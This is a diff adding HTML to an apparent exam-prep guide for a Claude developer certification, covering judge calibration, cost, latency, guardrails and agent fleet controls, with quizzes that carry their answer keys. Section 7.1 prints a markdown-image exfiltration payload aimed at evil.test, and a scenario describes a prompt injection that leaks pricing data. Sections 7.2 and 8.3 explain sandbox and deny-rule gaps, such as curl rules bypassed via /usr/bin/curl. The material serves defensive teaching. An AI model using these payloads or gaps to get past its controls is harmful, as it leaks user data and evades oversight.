+          <li><strong>Slice-level release gates:</strong> Aggregate averages conceal regressions on smaller user groups. If a critical slice drops 13 points, the release gate must block even when the overall mean passes.</li>
+          <li><strong>Suite decay patterns:</strong>
+            <em>Saturation</em> (99–100% pass rate for months while production breaks) means the suite lacks cases for new features/failures.
+            <em>Contamination</em> (test items leaked into prompts or few-shot examples) inflates scores artificially.</li>
+          <li><strong>Paired multi-trial testing:</strong> Single-run differences can be pure sampling noise—run multiple trials per case and use paired comparisons across the same inputs.</li>
+        </ul>
+      </article>
+
+      <!-- 5.2 -->
+      <article class="subtopic-card" id="sub-5-2" data-keywords="llm as judge calibration human labels class imbalance kappa position bias verbosity bias drift">
+        <div class="subtopic-header">
+          <div class="subtopic-title-group">
+            <span class="index-num">5.2</span>
+            <h3 class="subtopic-title">LLM-as-Judge Calibration, Imbalance &amp; Bias Controls</h3>
+          </div>
+          <button type="button" class="review-toggle-btn" data-subid="5-2" aria-pressed="false" onclick="toggleSubtopicReview('5-2')">Mark reviewed</button>
+        </div>
+        <p>Never grant release-gating authority to an LLM judge simply because its outputs "look consistent" across two runs. Consistency is not accuracy—compare against expert human labels using <strong>chance-corrected agreement (inter-rater reliability)</strong> and per-class precision/recall.</p>
+        <div class="callout-grid">
+          <div class="callout-box callout-box--trap">
+            <div class="callout-tag">The Class-Imbalance Trap</div>
+            <p>If 95% of human-labeled answers are Passes, a trivial judge that passes everything scores 95.0% raw agreement! Always verify the judge's <strong>failure catch rate (recall on Fails)</strong> separately—94.3% overall agreement with only 8/30 (27%) failures caught means most bad outputs will ship.</p>
+          </div>
+          <div class="callout-box">
+            <div class="callout-tag">Four Judge Biases &amp; Fixes</div>
+            <p><strong>Position bias:</strong> Swap A/B order in pairwise grading. <strong>Verbosity bias:</strong> Rewrite the rubric to reward required facts and penalize padding, then re-check agreement on length-matched pairs (never fix by crudely truncating outputs). <strong>Self-preference &amp; drift:</strong> Pin the judge model version and re-validate calibration whenever traffic or prompts shift.</p>
+          </div>
+        </div>
+      </article>
+
+      <!-- 5.3 -->
+      <article class="subtopic-card" id="sub-5-3" data-keywords="online quality stratified sampling small tenant cluster randomization a/b test abandonment">
+        <div class="subtopic-header">
+          <div class="subtopic-title-group">
+            <span class="index-num">5.3</span>
+            <h3 class="subtopic-title">Online Quality Measurement, Stratification &amp; A/B Design</h3>
+          </div>
+          <button type="button" class="review-toggle-btn" data-subid="5-3" aria-pressed="false" onclick="toggleSubtopicReview('5-3')">Mark reviewed</button>
+        </div>
+        <ul class="clean-list">
+          <li><strong>Stratified sampling for small tenants:</strong> Uniform 0.5% random sampling leaves tiny tenants (&lt;0.1% of volume) invisible on weekly dashboards. Use <strong>stratified sampling with minimum per-tenant floors</strong> (keeping judge spend flat by trimming the largest tenants' share) and report per-tenant/per-topic scores.</li>
+          <li><strong>Avoid biased review samples:</strong> Quality scores computed only from analyst-selected or complaint tickets cannot replace a random audit sample.</li>
+          <li><strong>Cluster randomization when participants interact:</strong> If users in a group influence each other (e.g., classrooms, teams), randomize at the <strong>cluster level</strong> and analyze by cluster to avoid spillover contamination.</li>
+        </ul>
+      </article>
+
+      <!-- Domain 5 Scenario Check -->
+      <div class="scenario-box" id="quiz-d5">
+        <div class="scenario-header">
+          <span class="tag-amber">DOMAIN 05 SCENARIO CHECK</span>
+          <span class="dossier-meta">JUDGE CALIBRATION</span>
+        </div>
+        <p><strong>Scenario:</strong> A team wants an LLM judge to gate releases because it reaches 94.3% overall agreement with human auditors on a sample where 95% of answers are Passes and 5% (30 items) are Fails. Breakdowns show the judge caught only 8 of the 30 Fails. What should the team do before enabling the gate?</p>
+        <div class="scenario-options">
+          <button type="button" class="option-btn" onclick="checkScenario('d5', 0, false)"><span class="option-letter">A</span><span>Enable the gate immediately because 94.3% clears the team's 90% overall agreement target.</span></button>
+          <button type="button" class="option-btn" onclick="checkScenario('d5', 1, false)"><span class="option-letter">B</span><span>Raise the fail threshold until the judge rejects 5% of all answers to match the human failure rate.</span></button>
+          <button type="button" class="option-btn" onclick="checkScenario('d5', 2, true)"><span class="option-letter">C</span><span>Track failure catch rate (now 27%) and pass agreement separately, calibrate the rubric/judge until both are high against human labels, and withhold gating until then.</span></button>
+        </div>
+        <div class="scenario-feedback" id="fb-d5"></div>
+      </div>
+    </section>
+
+    <!-- ================================================================== -->
+    <!-- DOMAIN 6 -->
+    <!-- ================================================================== -->
+    <section class="domain-section" id="domain-6" data-domain="6">
+      <div class="dossier-bar">
+        <div class="dossier-bar-left">
+          <span class="dossier-pill">DOMAIN 06</span>
+          <span class="dossier-meta">8% OF EXAM · ~5 SCORED QUESTIONS</span>
+        </div>
+        <span class="dossier-meta" id="d6-counter">0 / 3 REVIEWED</span>
+      </div>
+      <h2 class="section-title">Cost and Latency Optimization at Scale</h2>
+      <p class="standfirst">Model fleet spend by segment and billed token type, design prefix caches that actually hit, and separate time-to-first-token from total completion latency before pulling any lever.</p>
+
+      <!-- 6.1 -->
+      <article class="subtopic-card" id="sub-6-1" data-keywords="cost modeling cascade routing deterministic validation budget reservation gateway batch">
+        <div class="subtopic-header">
+          <div class="subtopic-title-group">
+            <span class="index-num">6.1</span>
+            <h3 class="subtopic-title">Fleet Cost Modeling, Model Cascades &amp; Per-Tenant Budgets</h3>
+          </div>
+          <button type="button" class="review-toggle-btn" data-subid="6-1" aria-pressed="false" onclick="toggleSubtopicReview('6-1')">Mark reviewed</button>
+        </div>
+        <ul class="clean-list">
+          <li><strong>Segment before forecasting:</strong> Never multiply a pilot-wide average by fleet volume when population mix differs (e.g., an urban pilot vs. mostly rural statewide rollout). Measure <code>input</code>, <code>cache_read</code>, <code>cache_write</code>, and <code>output</code> tokens per segment, price each token class at its own tier rate, and sum across forecasted segment volumes.</li>
+          <li><strong>Evaluate cascades per completed/accepted task:</strong> Routing to a fast tier first and escalating on uncalibrated self-reported confidence can cost <em>more</em> than a single tier. Replace confidence cutoffs with <strong>deterministic validation</strong> (schema/taxonomy checks) so only genuinely invalid outputs escalate—or test a smaller tier thoroughly and escalate only on measured failure categories.</li>
+          <li><strong>Enforce per-tenant spend in the gateway:</strong> Rate limits throttle everyone without tracking monthly budgets, and workspace caps can lag slightly on batches. Check a <strong>gateway counter before each call and reserve the request's maximum cost</strong> to stop runaway tenant loops immediately.</li>
+        </ul>
+      </article>
+
+      <!-- 6.2 -->
+      <article class="subtopic-card" id="sub-6-2" data-keywords="prompt caching prefix order tools system messages breakpoint cold start 40 requests diagnostics">
+        <div class="subtopic-header">
+          <div class="subtopic-title-group">
+            <span class="index-num">6.2</span>
+            <h3 class="subtopic-title">Prompt Caching Mechanics, Prefix Order &amp; Diagnostics</h3>
+          </div>
+          <button type="button" class="review-toggle-btn" data-subid="6-2" aria-pressed="false" onclick="toggleSubtopicReview('6-2')">Mark reviewed</button>
+        </div>
+        <div class="callout-grid">
+          <div class="callout-box">
+            <div class="callout-tag">Strict Prefix Order: Tools → System → Messages</div>
+            <p>A cache hit requires an identical prefix up to the breakpoint. Putting per-request instructions at the <em>start</em> of the system prompt busts the cache for everything after it. Place static definitions/manuals first, add breakpoints by change cadence, and append dynamic per-turn guidance in the latest turn.</p>
+          </div>
+          <div class="callout-box callout-box--rule">
+            <div class="callout-tag">Diagnosing Zero Cache Hits &amp; Stampedes</div>
+            <p>Log <code>cache_read_input_tokens</code> and <code>cache_creation_input_tokens</code>, and pass consecutive response IDs to <strong>cache diagnostics</strong> to pinpoint the exact diverging block. If 40 concurrent jobs launch on a cold cache simultaneously, all 40 write! <strong>Send one priming request first</strong> and wait for its response to begin before launching the other 39.</p>
+          </div>
+        </div>
+      </article>
+
+      <!-- 6.3 -->
+      <article class="subtopic-card" id="sub-6-3" data-keywords="latency ttft total latency streaming structured outputs parallel tools effort">
+        <div class="subtopic-header">
+          <div class="subtopic-title-group">
+            <span class="index-num">6.3</span>
+            <h3 class="subtopic-title">Latency Engineering: TTFT vs. Total Completion Time</h3>
+          </div>
+          <button type="button" class="review-toggle-btn" data-subid="6-3" aria-pressed="false" onclick="toggleSubtopicReview('6-3')">Mark reviewed</button>
+        </div>
+        <p>Measure the latency profile first. Fixes that speed up Time-to-First-Token (TTFT) do not shorten backend batch waits, and streaming does not help when a backend must wait for the complete JSON.</p>
+        <div class="table-wrap">
+          <table>
+            <thead>
+              <tr>
+                <th>Bottleneck</th>
+                <th>Symptoms in Traces</th>
+                <th>Right Levers</th>
+              </tr>
+            </thead>
+            <tbody>
+              <tr>
+                <td><strong>Time-to-First-Token (TTFT)</strong></td>
+                <td>Human screen stays blank for seconds while long prefix prefills, then finishes fast.</td>
+                <td><strong>Prompt caching</strong> on the shared prefix + <strong>streaming</strong> so tokens appear immediately.</td>
+              </tr>
+              <tr>
+                <td><strong>Total Completion / Output Generation</strong></td>
+                <td>Backend waits for 1,700 tokens of prose before parsing 3 fields.</td>
+                <td>Request only needed fields via <strong>structured outputs</strong> (cuts output from 1,700 to ~40 tokens; never truncate with low <code>max_tokens</code>!).</td>
+              </tr>
+              <tr>
+                <td><strong>Sequential Tool Turns / Reasoning</strong></td>
+                <td>Agent calls 3 independent lookups one after another or over-thinks simple steps.</td>
+                <td><strong>Parallel tool execution</strong> (stage time = slowest lookup), fewer turns, and lower <code>effort</code> level.</td>
+              </tr>
+            </tbody>
+          </table>
+        </div>
+      </article>
+
+      <!-- Domain 6 Scenario Check -->
+      <div class="scenario-box" id="quiz-d6">
+        <div class="scenario-header">
+          <span class="tag-amber">DOMAIN 06 SCENARIO CHECK</span>
+          <span class="dossier-meta">CACHE &amp; LATENCY</span>
+        </div>
+        <p><strong>Scenario:</strong> A backend service classifies applications into a risk band and reason codes. It prompts with 1,200 tokens and generates 1,700 tokens of narrative before a parser extracts the codes. Traces show output generation takes nearly all of the 12-second latency, and quality must stay intact. Which change cuts end-to-end latency most directly?</p>
+        <div class="scenario-options">
+          <button type="button" class="option-btn" onclick="checkScenario('d6', 0, false)"><span class="option-letter">A</span><span>Enable streaming on the API call and add a prompt cache breakpoint on the 1,200-token prompt.</span></button>
+          <button type="button" class="option-btn" onclick="checkScenario('d6', 1, true)"><span class="option-letter">B</span><span>Request only the risk band, codes, and confidence via structured outputs so no narrative prose is generated.</span></button>
+          <button type="button" class="option-btn" onclick="checkScenario('d6', 2, false)"><span class="option-letter">C</span><span>Lower <code>max_tokens</code> to 300 so generation stops early and the parser extracts partial fields.</span></button>
+        </div>
+        <div class="scenario-feedback" id="fb-d6"></div>
+      </div>
+    </section>
+
+    <!-- ================================================================== -->
+    <!-- DOMAIN 7 -->
+    <!-- ================================================================== -->
+    <section class="domain-section" id="domain-7" data-domain="7">
+      <div class="dossier-bar">
+        <div class="dossier-bar-left">
+          <span class="dossier-pill">DOMAIN 07</span>
+          <span class="dossier-meta">11% OF EXAM · ~7 SCORED QUESTIONS</span>
+        </div>
+        <span class="dossier-meta" id="d7-counter">0 / 3 REVIEWED</span>
+      </div>
+      <h2 class="section-title">Runtime Guardrails and Production Security</h2>
+      <p class="standfirst">Break the lethal trio of private data, untrusted input, and external egress deterministically—never with system-prompt wishes—and replace static API keys with attributable short-lived identities.</p>
+
+      <!-- 7.1 -->
+      <article class="subtopic-card" id="sub-7-1" data-keywords="lethal trio prompt injection exfiltration markdown image url renderer hook pretooluse memory poisoning">
+        <div class="subtopic-header">
+          <div class="subtopic-title-group">
+            <span class="index-num">7.1</span>
+            <h3 class="subtopic-title">The Lethal Trio &amp; Deterministic Layered Defenses</h3>
+          </div>
+          <button type="button" class="review-toggle-btn" data-subid="7-1" aria-pressed="false" onclick="toggleSubtopicReview('7-1')">Mark reviewed</button>
+        </div>
+        <p><strong>Rule 7:</strong> <em>Private data access + Untrusted input + External egress path</em> together form an exfiltration design. Any two are usually survivable; all three together require deterministic controls outside the model to break at least one leg:</p>
+        <ul class="clean-list">
+          <li><strong>Break Data Access:</strong> Enforce <strong>least-privilege database credentials</strong> scoped strictly to the current task/tenant (read-only where possible, separate write scope), so injected instructions physically cannot query other tenants.</li>
+          <li><strong>Harden the Input Boundary:</strong> Deliver third-party content inside JSON-encoded <code>tool_result</code> blocks (never inside system prompts), screen tool outputs with a small classifier, summarize web content at the boundary, and require <strong>provenance + review before writing untrusted inputs to <code>/memories</code></strong> (prevents memory poisoning).</li>
+          <li><strong>Close Egress Paths Deterministically:</strong> Use a <strong>PreToolUse / outbound hook</strong> to strip forbidden identifiers at the boundary; restrict UI markdown/image renderers to <strong>first-party domains and strip external URLs</strong> (blocks silent leaks via <code>![img](https://evil.test/?data=...)</code>); require human release approval on outbound messages.</li>
+        </ul>
+      </article>
+
+      <!-- 7.2 -->
+      <article class="subtopic-card" id="sub-7-2" data-keywords="sandbox bash read webfetch container network none cap-drop non-root proxy red team owasp nist">
+        <div class="subtopic-header">
+          <div class="subtopic-title-group">
+            <span class="index-num">7.2</span>
+            <h3 class="subtopic-title">Sandboxing Boundaries, Container Isolation &amp; Red-Teaming</h3>
+          </div>
+          <button type="button" class="review-toggle-btn" data-subid="7-2" aria-pressed="false" onclick="toggleSubtopicReview('7-2')">Mark reviewed</button>
+        </div>
+        <div class="callout-grid">
+          <div class="callout-box callout-box--trap">
+            <div class="callout-tag">Claude Code Sandbox Scope Trap</div>
+            <p>The Claude Code sandbox applies <strong>only to Bash commands</strong>. Built-in tools (<code>Read</code>, <code>Edit</code>, <code>WebFetch</code>, <code>WebSearch</code>) follow permission rules instead (so <code>denyRead</code> does not block <code>Read</code>), and command hooks, local MCP servers, and <code>excludedCommands</code> run unsandboxed.</p>
+          </div>
+          <div class="callout-box">
+            <div class="callout-tag">Hardened Production Container &amp; Red-Teaming</div>
+            <p>Isolate code-executing agents in containers with <code>--network none</code>, read-only mounts, <code>--cap-drop ALL</code>, non-root user, no host <code>~/.ssh</code> or <code>~/.aws</code> mounts, and an <strong>external egress proxy holding credentials</strong>. Design red-team tests (OWASP LLM Top 10 &amp; NIST AI RMF) around <strong>indirect injections in real documents/emails connected to live tool sinks</strong>—not just chat-window jailbreaks with canned tools.</p>
+          </div>
+        </div>
+      </article>
+
+      <!-- 7.3 -->
+      <article class="subtopic-card" id="sub-7-3" data-keywords="oidc workload identity federation ant auth status anthropic_api_key audit log pii redact">
+        <div class="subtopic-header">
+          <div class="subtopic-title-group">
+            <span class="index-num">7.3</span>
+            <h3 class="subtopic-title">Workload Identity Federation &amp; Privacy-Safe Audit Trails</h3>
+          </div>
+          <button type="button" class="review-toggle-btn" data-subid="7-3" aria-pressed="false" onclick="toggleSubtopicReview('7-3')">Mark reviewed</button>
+        </div>
+        <ul class="clean-list">
+          <li><strong>Workload Identity Federation (OIDC):</strong> Replace shared static API keys in CI/agents with OIDC token exchange mapping each repo/deployment to its own service account with short-lived tokens—eliminating static secret leaks and giving every call an attributable identity.</li>
+          <li><strong>Credential Precedence Check:</strong> <code>ANTHROPIC_API_KEY</code> overrides federation variables! Unset <code>ANTHROPIC_API_KEY</code> across CI secrets, container envs, and shell profiles, then verify with <code>ant auth status</code>.</li>
+          <li><strong>Investigable Audit Logs Without Credential/PII Exposure:</strong> Compliance needs who acted, signed approval tokens, which tool ran on which resource, and what was decided—but never log raw prompts/tool payloads verbatim into broadly readable stores where customer PII or pasted API keys leak. Redact sensitive fields and restrict audit-store access.</li>
+        </ul>
+      </article>
+
+      <!-- Domain 7 Scenario Check -->
+      <div class="scenario-box" id="quiz-d7">
+        <div class="scenario-header">
+          <span class="tag-amber">DOMAIN 07 SCENARIO CHECK</span>
+          <span class="dossier-meta">EXFILTRATION &amp; IDENTITY</span>
+        </div>
+        <p><strong>Scenario:</strong> A contract-analysis agent reads uploaded vendor contracts (untrusted text), queries internal pricing records, and displays rich markdown summaries with rendered images in an internal portal. Red-teamers embed an instruction in a contract telling the agent to append secret pricing clauses to a markdown image URL pointing to an external server, leaking data when the reviewer's browser loads the summary. What closes this path?</p>
+        <div class="scenario-options">
+          <button type="button" class="option-btn" onclick="checkScenario('d7', 0, false)"><span class="option-letter">A</span><span>Add a strict system prompt rule forbidding the agent from placing contract or pricing text inside URLs.</span></button>
+          <button type="button" class="option-btn" onclick="checkScenario('d7', 1, true)"><span class="option-letter">B</span><span>Restrict the portal's markdown/image renderer to first-party domains and strip all other external URLs before display.</span></button>
+          <button type="button" class="option-btn" onclick="checkScenario('d7', 2, false)"><span class="option-letter">C</span><span>Log every outgoing image URL requested by the renderer so security can audit leaked clauses weekly.</span></button>
+        </div>
+        <div class="scenario-feedback" id="fb-d7"></div>
+      </div>
+    </section>
+
+    <!-- ================================================================== -->
+    <!-- DOMAIN 8 -->
+    <!-- ================================================================== -->
+    <section class="domain-section" id="domain-8" data-domain="8">
+      <div class="dossier-bar">
+        <div class="dossier-bar-left">
+          <span class="dossier-pill">DOMAIN 08</span>
+          <span class="dossier-meta">10% OF EXAM · ~6 SCORED QUESTIONS</span>
+        </div>
+        <span class="dossier-meta" id="d8-counter">0 / 3 REVIEWED</span>
+      </div>
+      <h2 class="section-title">Agent Fleet Operations for Software Delivery</h2>
+      <p class="standfirst">Coordinate parallel coding agents on isolated worktrees, calibrate AI code review in shadow mode with fresh reviewer contexts, and lock down organization-wide fleets via managed settings and network egress.</p>
+
+      <!-- 8.1 -->
+      <article class="subtopic-card" id="sub-8-1" data-keywords="parallel coding agents git worktree hotspot serialize merge queue dependency lockfile">
+        <div class="subtopic-header">
+          <div class="subtopic-title-group">
+            <span class="index-num">8.1</span>
+            <h3 class="subtopic-title">Parallel Coding Agents, Worktrees &amp; Merge Queues</h3>
+          </div>
+          <button type="button" class="review-toggle-btn" data-subid="8-1" aria-pressed="false" onclick="toggleSubtopicReview('8-1')">Mark reviewed</button>
+        </div>
+        <p>Running multiple coding agents in one directory causes colliding edits and clobbered test runs. Isolate each agent in its own <strong>Git worktree</strong> decomposed along module boundaries.</p>
+        <p><strong>Serializing Hotspots:</strong> If 24 agents all need edits to the same 3 shared files, land those shared foundation edits in <strong>one serial step first</strong>, branch every worktree from that commit, and land completed branches through a <strong>merge queue</strong> that runs the full integration suite one branch at a time (never defer 24 branches to one giant final merge where failures cannot be traced).</p>
+      </article>
+
+      <!-- 8.2 -->
+      <article class="subtopic-card" id="sub-8-2" data-keywords="ai code review shadow mode fresh context calibration branch protection human owner">
+        <div class="subtopic-header">
+          <div class="subtopic-title-group">
+            <span class="index-num">8.2</span>
+            <h3 class="subtopic-title">AI Code Review: Shadow Mode, Fresh Context &amp; Human Ownership</h3>
+          </div>
+          <button type="button" class="review-toggle-btn" data-subid="8-2" aria-pressed="false" onclick="toggleSubtopicReview('8-2')">Mark reviewed</button>
+        </div>
+        <ul class="clean-list">
+          <li><strong>Start in shadow mode, gate by category:</strong> Run AI review silently alongside humans first. Measure precision and human agreement <strong>category by category</strong>—blocking merges on noisy style comments breeds routine overrides and destroys trust.</li>
+          <li><strong>Fresh reviewer context (critical!):</strong> Never run an AI reviewer inside the authoring agent's session; sharing the author's reasoning causes rubber-stamping (~97% approval rates) and echoes the same blind spots. Give the reviewer a <strong>fresh context containing only the diff, spec, and test results</strong>.</li>
+          <li><strong>Enforce human accountability:</strong> When developers skim PRs because "Claude already checked it," neither a PR checkbox nor a mandatory AI status check keeps humans accountable. Enable <strong>branch protection requiring an approving review from a human code owner who did not author the PR</strong>.</li>
+        </ul>
+      </article>
+
+      <!-- 8.3 -->
+      <article class="subtopic-card" id="sub-8-3" data-keywords="managed settings egress gateway mcp allowlist dontask bypasspermissions disallowed_tools dependency bump">
+        <div class="subtopic-header">
+          <div class="subtopic-title-group">
+            <span class="index-num">8.3</span>
+            <h3 class="subtopic-title">Unattended Fleets &amp; Organization-Wide Managed Controls</h3>
+          </div>
+          <button type="button" class="review-toggle-btn" data-subid="8-3" aria-pressed="false" onclick="toggleSubtopicReview('8-3')">Mark reviewed</button>
+        </div>
+        <ul class="clean-list">
+          <li><strong>Permission enforcement for headless/unattended services:</strong> Remember that <code>allowed_tools</code> does <em>not</em> constrain <code>bypassPermissions</code> mode, and <code>Bash(curl *)</code> in <code>disallowed_tools</code> misses <code>/usr/bin/curl</code> or <code>sh -c</code>. Use <strong><code>dontAsk</code> mode</strong> (denies anything not pre-approved in <code>allowed_tools</code>) and add <code>Bash</code> to <code>disallowed_tools</code> if no shell commands may run.</li>
+          <li><strong>State-aware recurring jobs:</strong> A weekly dependency-bumping cron starting from a clean clone will open duplicate lockfile-conflicting PRs every Monday unless it checks open/existing PR state first (dedupe + update/skip).</li>
+          <li><strong>Two-point gateway &amp; telemetry enforcement:</strong> On corporate laptops, deploy <strong>managed settings</strong> (top of settings precedence—cannot be weakened by repo configs or developer env vars) pinning the LLM gateway URL, central OTel collector, and vetted MCP allowlist (each server with an owner and re-review expiration date). On unmanaged CI runners, add a <strong>corporate network egress rule</strong> blocking direct provider API hosts except from the gateway.</li>
+          <li><strong>Distributing fleet workflows:</strong> Share proven patterns via <strong>versioned plugin packages with config-based extensions</strong> rather than copy-pasted repos or forcing every team onto a single rigid agent.</li>
+        </ul>
+      </article>
+
+      <!-- Domain 8 Scenario Check -->
+      <div class="scenario-box" id="quiz-d8">
+        <div class="scenario-header">
+          <span class="tag-amber">DOMAIN 08 SCENARIO CHECK</span>
+          <span class="dossier-meta">FLEET SECURITY &amp; REVIEW</span>
+        </div>
+        <p><strong>Scenario:</strong> An organization wants every Claude Code session on managed laptops and every CI pipeline script to route through the company LLM gateway for DLP inspection, and wants a read-only triage agent in production to run strictly with three read tools and zero shell execution. Which controls enforce both?</p>
+        <div class="scenario-options">
+          <button type="button" class="option-btn" onclick="checkScenario('d8', 0, false)"><span class="option-letter">A</span><span>Add gateway URLs to every repo's project settings, keep the triage agent in <code>bypassPermissions</code> with <code>allowed_tools</code> set to the three read tools, and block <code>Bash(curl *)</code>.</span></button>
+          <button type="button" class="option-btn" onclick="checkScenario('d8', 1, true)"><span class="option-letter">B</span><span>Deploy managed settings on laptops pinning the gateway endpoint plus corporate egress blocks for CI runners; switch the triage agent to <code>dontAsk</code> with the three read tools in <code>allowed_tools</code> and <code>Bash</code> in <code>disallowed_tools</code>.</span></button>
+          <button type="button" class="option-btn" onclick="checkScenario('d8', 2, false)"><span class="option-letter">C</span><span>Compare gateway logs to provider invoices monthly, and add a <code>PreToolUse</code> hook that logs any Bash or Write calls for weekly security review.</span></button>
+        </div>
+        <div class="scenario-feedback" id="fb-d8"></div>
+      </div>
+    </section>
+
+    <!-- ================================================================== -->
+    <!-- CHEAT SHEET: DECISION RULES & TRAP PATTERNS -->
+    <!-- ================================================================== -->
+    <section class="domain-section" id="cheat-sheet">
+      <div class="dossier-bar">
+        <div class="dossier-bar-left">
+          <span class="dossier-pill">DAY-BEFORE BRIEFING</span>
+          <span class="dossier-meta">14 DECISION RULES · 9 GOLDEN LAWS · TRAP PATTERNS</span>
+        </div>
+      </div>
+      <h2 class="section-title">Exam Decision Matrix &amp; Trap Patterns</h2>
+      <p class="standfirst">Most CCDV-P questions present operational evidence and test whether you pick the targeted causal fix over something that merely helps a little or acts at the wrong layer.</p>
+
+      <div class="table-wrap">
+        <table>
+          <thead>
+            <tr>
+              <th>If the Scenario Is About…</th>
+              <th>The Correct Answer Usually…</th>
+            </tr>
+          </thead>
+          <tbody id="decision-rules-body">
+            <tr data-rule="security exploit injection exfiltration"><td><strong>A security exploit path</strong></td><td>Adds a <strong>deterministic control outside the model</strong> (allowlist, approval gate, scoped DB credentials, renderer restriction, sandbox). Never "stronger prompt", "lower effort", or "just log it".</td></tr>
+            <tr data-rule="mixed failures retry 429 400 refusal max_tokens"><td><strong>Mixed failures in a retry path</strong></td><td><strong>Classifies</strong> them first: exponential backoff + jitter for <code>429</code>/<code>5xx</code>, fix payload for <code>400</code>, bigger budget/structured output for <code>max_tokens</code>, separate human/fallback path for HTTP 200 <code>refusal</code>.</td></tr>
+            <tr data-rule="judge ai reviewer new model snapshot"><td><strong>An LLM judge, AI reviewer, or new model</strong></td><td><strong>Calibrates against human labels or runs in shadow mode first</strong>, and pins dated snapshots before granting gating authority.</td></tr>
+            <tr data-rule="outage regression production prompt"><td><strong>An active outage or quality regression</strong></td><td><strong>Mitigates first</strong> (config rollback or flag flip) and confirms recovery, then root-causes offline.</td></tr>
+            <tr data-rule="postmortem incident regression eval"><td><strong>Follow-up after an incident</strong></td><td>Adds both a <strong>regression eval</strong> (testing actions &amp; edge cases) and <strong>automated monitoring/alerts</strong> in a blameless postmortem.</td></tr>
+            <tr data-rule="failure origin isolate model harness tool data"><td><strong>A complex or intermittent agent failure</strong></td><td><strong>Localizes the origin</strong> (model / harness / tool / data) and uses repeated trials before patching.</td></tr>
+            <tr data-rule="cost caching batch effort routing cascade"><td><strong>Cost optimization</strong></td><td>Applies <strong>caching &amp; hygiene → Message Batches → effort → deterministic cascades</strong>; judges cost <strong>per completed accepted task</strong>.</td></tr>
+            <tr data-rule="latency ttft streaming parallel structured"><td><strong>Latency reduction</strong></td><td>Separates <strong>TTFT</strong> (streaming, caching) from <strong>total latency</strong> (structured outputs, parallel tools, fewer turns, lower effort).</td></tr>
+            <tr data-rule="retrieval quality rag hybrid contextual rewrite"><td><strong>Retrieval &amp; grounding quality</strong></td><td><strong>Diagnoses by stage</strong>: ingestion/contextual retrieval → query rewrite → hybrid recall@k → reranking → citations &amp; groundedness.</td></tr>
+            <tr data-rule="long-running durable checkpoint idempotency resume"><td><strong>Long-running durable agents</strong></td><td>Mirrors transcripts to shared store, <strong>checkpoints after writes</strong>, uses <strong>idempotency keys</strong> before external calls, and records model/prompt version.</td></tr>
+            <tr data-rule="context limit compaction memory tool search subagent"><td><strong>Context limits</strong></td><td>Uses <strong>context editing / programmatic calling</strong> (tool results), <strong>compaction</strong> (history), <strong>memory</strong> (cross-session), <strong>tool search</strong> (catalogs), or <strong>subagents</strong> (heavy reading).</td></tr>
+            <tr data-rule="workflow vs agent trace data"><td><strong>Workflow vs. agent design</strong></td><td>Follows <strong>production trace data</strong>; routes fixed high-volume paths to coded workflows and unusual cases to agents.</td></tr>
+            <tr data-rule="parallel coding agents worktrees merge queue"><td><strong>Parallel coding agents</strong></td><td>Uses isolated <strong>Git worktrees</strong>, decomposes along module boundaries, <strong>serializes shared-file hotspots</strong>, and uses a merge queue.</td></tr>
+            <tr data-rule="unattended agents budgets dedupe escalation"><td><strong>Unattended agents</strong></td><td>Enforces <code>dontAsk</code>/least privilege, per-tenant budgets, state dedupe, Git-branch checkpoints, notifications, and human escalation.</td></tr>
+          </tbody>
+        </table>
+      </div>
+
+      <details class="deep-dive">
+        <summary>Expand: Nine Day-Before Rules &amp; Common Distractor Traps</summary>
+        <ul class="clean-list">
+          <li><strong>Rule 1:</strong> Tell a rate limit, a safety refusal (HTTP 200), and a context-window stop apart before retrying.</li>
+          <li><strong>Rule 2:</strong> Name the binding constraint (ITPM vs. RPM vs. batch cost) before tuning capacity.</li>
+          <li><strong>Rule 3:</strong> Treat refusals as a first-class diagnosable failure class, never an edge case to swallow.</li>
+          <li><strong>Rule 4:</strong> Instrument the entire loop (spans across async tools, per-type token usage, cache diagnostics, post-update drift).</li>
+          <li><strong>Rule 5:</strong> Judge the judge—check chance-corrected agreement and per-class failure recall, not raw overall % on imbalanced data.</li>
+          <li><strong>Rule 6:</strong> Route and cache on measured per-token cost; separate TTFT from total latency.</li>
+          <li><strong>Rule 7:</strong> Private data + untrusted input + external egress = exfiltration trio; break it deterministically.</li>
+          <li><strong>Rule 8:</strong> Irreversible actions get deterministic gates, never prompt instructions.</li>
+          <li><strong>Rule 9:</strong> Introduce AI code review in shadow mode with a fresh context (never inside the authoring session).</li>
+          <li><strong>Watch out for multi-select distractors:</strong> Avoid answers claiming "all requirements met, no trade-off", "wait 24h before rolling back", "ask the model why it timed out", "shared service account with weekly rotation", or "rely on a PR checkbox for human review". Every selected option on multi-select items must be independently defensible—there is no partial credit.</li>
+        </ul>
+      </details>
+    </section>
+
+    <!-- ================================================================== -->
+    <!-- CCAR-P ARCHITECT CROSSWALK -->
+    <!-- ================================================================== -->
+    <section class="domain-section" id="ccarp-bridge">
+      <div class="dossier-bar">
+        <div class="dossier-bar-left">
+          <span class="dossier-pill">ARCHITECT APPENDIX</span>
+          <span class="dossier-meta">CCAR-P (V1.1, DEC 7, 2026) · 7 DOMAINS &amp; KEY DISTINCTIONS</span>
+        </div>
+      </div>
+      <h2 class="section-title">Claude Certified Architect – Professional (CCAR-P) Crosswalk</h2>
+      <p class="standfirst">If your study sources also span the Architect-tier exam (70 questions, 120 minutes, 720 passing score), use this crosswalk to link CCDV-P engineering operations to CCAR-P solution design and governance.</p>
+
+      <div class="table-wrap">
+        <table>
+          <thead>
+            <tr>
+              <th>CCAR-P Domain (v1.1)</th>
+              <th>Weight</th>
+              <th>Key Architect Concepts Beyond CCDV-P Operations</th>
+            </tr>
+          </thead>
+          <tbody>
+            <tr><td><strong>1. Solution Design &amp; Architecture</strong></td><td>18%</td><td>Task delegation by reversibility/stakes/accountability; choosing augmented vs. workflow vs. agentic vs. Skills-based pattern; <strong>ZDR is not data residency</strong>; deployment surface selection (1P API vs. Bedrock/Vertex/Foundry) and naming the trade-off.</td></tr>
+            <tr><td><strong>2. Claude Models, Prompting &amp; Context</strong></td><td>13%</td><td>Model tier selection against binding constraints; diagnosing underspecified system prompts without over-constraining; native thinking with effort; cache breakpoints by change cadence.</td></tr>
+            <tr><td><strong>3. Integration</strong></td><td>21%</td><td>Trimming bloated tool configs; MCP vs. direct API vs. A2A selection from reuse, latency, security, and state; avoiding protocol layers on one-off integrations; idempotent retries.</td></tr>
+            <tr><td><strong>4. Evaluation, Testing &amp; Optimization</strong></td><td>17%</td><td>Deriving evals directly from business outcomes; judge bias &amp; multi-trial experimental design; deprecation migration planning.</td></tr>
